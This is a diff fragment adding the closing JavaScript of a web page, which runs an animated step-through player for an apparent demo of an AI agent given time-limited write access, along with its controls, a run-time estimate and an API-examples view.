+      var m = posterOn ? (posterEl.getAttribute('data-mode') === 'again' ? 'again' : 'start') : (auto ? 'pause' : 'play');
+      playB.setAttribute('data-mode', m === 'pause' ? 'pause' : 'play');
+      var L = $('.pl-playl', playB), t = { start: 'Play the session', again: 'Play again', pause: 'Pause', play: 'Play' }[m]; if (L.textContent !== t) L.textContent = t;
+      var e = $('.pl-eta', playB); if (e.hidden !== (m !== 'start')) e.hidden = m !== 'start';
+    }
+    playB.addEventListener('click', function () {
+      interacted = true;
+      if (posterOn) { startAt(0); return; }
+      if (waitNext) { continueNext(); return; }
+      toggle();
+    });
+    syncPlay();
+    function toggle() {
+      interacted = true;
+      if (waitNext) { continueNext(); return; }
+
+      if (auto) { auto = false; settle(cur); syncPlay(); return; }
+      auto = true; started = true; runBeat(cur >= N - 1 ? 0 : cur + 1); syncPlay();
+    }
+    function inView() { var r = stage.getBoundingClientRect(); return r.top < innerHeight * 0.7 && r.bottom > innerHeight * 0.3; }
+    // skip: finish this beat at once and go on to the next (while playing); when paused, step to the next beat
+    function skip() {
+      interacted = true;
+      if (waitNext) { continueNext(); return; }
+      if (auto && cur < N - 1) { settle(cur); auto = true; started = true; runBeat(cur + 1); }
+      else if (cur < N - 1) { jump(cur + 1); }
+      else { jump(cur); }
+    }
+    var CTL = 'a, button, input, textarea, select, summary, [contenteditable]';
+    document.addEventListener('keydown', function (e) {
+      if (e.altKey || e.ctrlKey || e.metaKey || e.shiftKey || posterOn || root.classList.contains('api-view')) return;
+      var t = e.target, inside = root.contains(t), ctl = !!(t && t.closest && t.closest(CTL)), field = t && /^(INPUT|TEXTAREA|SELECT)$/.test(t.tagName);
+      if (field || (ctl && !inside)) return;
+      if (e.key === 'ArrowRight' && (inside || inView())) { e.preventDefault(); skip(); }
+      else if (e.key === 'ArrowLeft' && (inside || inView())) { e.preventDefault(); interacted = true; jump(cur - 1); }
+      else if (e.key === ' ' && inside && !ctl) { e.preventDefault(); if (!e.repeat) skip(); }
+      else if ((e.key === 'p' || e.key === 'P') && inView() && (!ctl || inside)) { toggle(); }
+    });
+    // a click on the stage pauses or resumes; on a touch screen a tap skips (the dashes still jump)
+    stage.addEventListener('click', function (e) {
+      if (posterOn || (e.target.closest && e.target.closest('button, a, summary'))) return;
+      if (window.getSelection().toString()) return;
+      if (touchOnly) skip(); else toggle();
+    });
+    addEventListener('resize', function () { if (!running && !root.classList.contains('api-view')) { var k = cur, w = waitNext; settle(k); if (w) showNext(k); } });
+    // the poster: the session starts only when asked
+    var posterEl = $('.pl-poster', root), bigS = $('.pl-eta', root), hcol = $('.pl-hostcol', root), vbox = $('.pl-vmbox', root);
+    // the run time: the same per-beat estimate the progress dashes use, summed (so it follows ?pace=), said in whole minutes
+    // (the 1400 a beat is the caption's settle and the like; a host beat's typing and its output lines are counted here as they are played)
+    function runSecs() {
+      var t = 0, sh = 0;
+      for (var k = 0; k < N; k++) {
+        var b = beats[k]; for (var i = Math.max(0, sh - 1); i < b.p - 1; i++) t += streamDelay(i); sh = Math.max(sh, b.p);
+        if (b.kind === 'host') { var n = (b.h.typed || '').length, stack = soloStack(b); if (!b.h.instant && n) t += Math.min(PC.typePerChar, PC.typeBudget / n) * n / (stack ? 3 : 1) + PC.settleTyped; (b.h.out || []).forEach(function (o) { if (!stack) t += lineMs(o); }); t += partsHold(b); }
+        t += 1400 + holdFor(b) + PC.gap;
+      }
+      return t / 1000;
+    }
+    function etaText(sec) { if (sec < 90) return 'about a minute'; var m = sec / 60, w = Math.floor(m), f = m - w; if (f < 0.25) return w === 1 ? 'about a minute' : 'about ' + w + ' minutes'; if (f < 0.75) return 'about ' + w + '\u00bd minutes'; return 'about ' + (w + 1) + ' minutes'; }
+    var RUN = runSecs(); bigS.textContent = etaText(RUN); window.__runSecs = RUN;
+    $('.pl-duration', root).textContent = 'step through \u00b7 ' + etaText(RUN);
+    var coverTitle = $('.pl-cover h3', root).textContent, coverText = $('.pl-cover p', root).textContent;
+    function showPoster(mode) {
+      var focused = document.activeElement === playB;
+      var end = mode === 'again';
+      $('.pl-cover h3', root).textContent = end ? 'The comment is posted. Write access has expired.' : coverTitle;
+      $('.pl-cover p', root).textContent = end
+        ? 'The agent can still read tickets. The keys stayed on the host.'
+        : coverText;
+      $('.pl-cover', root).appendChild(playB);
+      posterOn = true; stage.classList.add('poster'); root.classList.add('is-poster'); posterEl.hidden = false;
+      posterEl.setAttribute('data-mode', mode); hcol.inert = true; vbox.inert = true; syncPlay(); setState();
+      if (focused) playB.focus({preventScroll:true});
+    }
+    function hidePoster() {
+      if (!posterOn) return;
+      var had = posterEl.contains(document.activeElement);
+      forwardB.before(playB);
+      posterOn = false; stage.classList.remove('poster'); root.classList.remove('is-poster'); posterEl.hidden = true; hcol.inert = false; vbox.inert = false; if (had) playB.focus({ preventScroll: true });
+    }
+    function startAt(k) {
+      interacted = true; started = true; hidePoster(); auto = true;
+      if (root.getBoundingClientRect().top < 40 || root.getBoundingClientRect().top > 92) {
+        root.scrollIntoView({block: 'start', behavior: calm ? 'instant' : 'smooth'});
+      }
+      if (k > 0) { settle(k - 1); hideCap(); }
+      auto = true; runBeat(k); syncPlay();
+    }
+    function go(k) { hideTip(); if (auto || posterOn) startAt(k); else jump(k); }
+    // Reading the transcript or switching tabs should not cost the next step.
+    function pauseSession() { if (auto && !posterOn) { auto = false; settle(cur); syncPlay(); } }
+    document.addEventListener('visibilitychange', function () { if (document.hidden) pauseSession(); });
+    new IntersectionObserver(function (entries) {
+      if (!entries[0].isIntersecting) pauseSession();
+    }).observe(root);
+    var nextB = document.createElement('button'); nextB.type = 'button'; nextB.className = 'pl-next'; nextB.hidden = true; stage.appendChild(nextB);
+    function showNext(k) { waitNext = true; nextB.innerHTML = 'Next: ' + esc(chaps[beats[k + 1].c].name) + '<span aria-hidden="true">\u2192</span>'; nextB.hidden = false; setState(); }
+    function continueNext() { var k = cur; waitNext = false; nextB.hidden = true; interacted = true; started = true; auto = true; runBeat(k + 1); syncPlay(); }
+    nextB.addEventListener('click', continueNext);
+    settle(0); showPoster('start');
+    // The examples are static. Switching views pauses playback at the current step.
+    var api = $('#api', root), views = $('.pl-views', root);
+    var examples = $$('article', api), actions = $('.api-actions', api);
+    function showExample(index) {
+      examples.forEach(function (example, i) {
+        example.hidden = i !== index;
+        actions.children[i].setAttribute('aria-pressed', i === index);
+      });
+    }
+    examples.forEach(function (example, i) {
+      var heading = $('h4', example), button = document.createElement('button');
+      button.type = 'button'; button.textContent = heading.textContent; heading.className = 'api-h';
+      button.addEventListener('click', function () { showExample(i); });
+      actions.appendChild(button);
+    });
+    showExample(0);
+    var duration = $('.api-time select', api);
+    function showExpiry() {
+      var ms = Number(duration.value) * 60000;
+      $('#api-ms', api).textContent = ms;
+      $('#api-end', api).textContent = new Date(Date.UTC(2026, 11, 20, 22, 20) + ms).toISOString();
+    }
+    duration.addEventListener('change', showExpiry);
+    showExpiry(); duration.parentElement.hidden = false;
+    function showApi(on) {
+      if (on) pauseSession();
+      root.classList.toggle('api-view', on);
+      api.hidden = !on;
+      $$('button', views).forEach(function (button) {
+        button.setAttribute('aria-pressed', (button.dataset.view === 'api') === on);
+      });
+      if (!on && !posterOn) {
+        var betweenChapters = waitNext;
+        settle(cur);
+        if (betweenChapters) showNext(cur);
+      }
+    }
+    api.hidden = true; views.hidden = false;
+    $$('button', views).forEach(function (button) {
+      button.addEventListener('click', function () {
+        var on = button.dataset.view === 'api';
+        if (on === !api.hidden) return;
+        showApi(on);
+        history.replaceState(null, '', on ? '#api' : '#player');
+        root.scrollIntoView({block: 'start'});
+      });
+    });
+    function syncView() {
+      if (location.hash === '#api') {
+        showApi(true);
+        root.scrollIntoView({block: 'start'});
+      } else if (location.hash === '#player' && !api.hidden) showApi(false);
+    }
+    addEventListener('hashchange', syncView);
+    syncView();
+
+  })();
+})();
+
+</script>
+</body>
+</html>
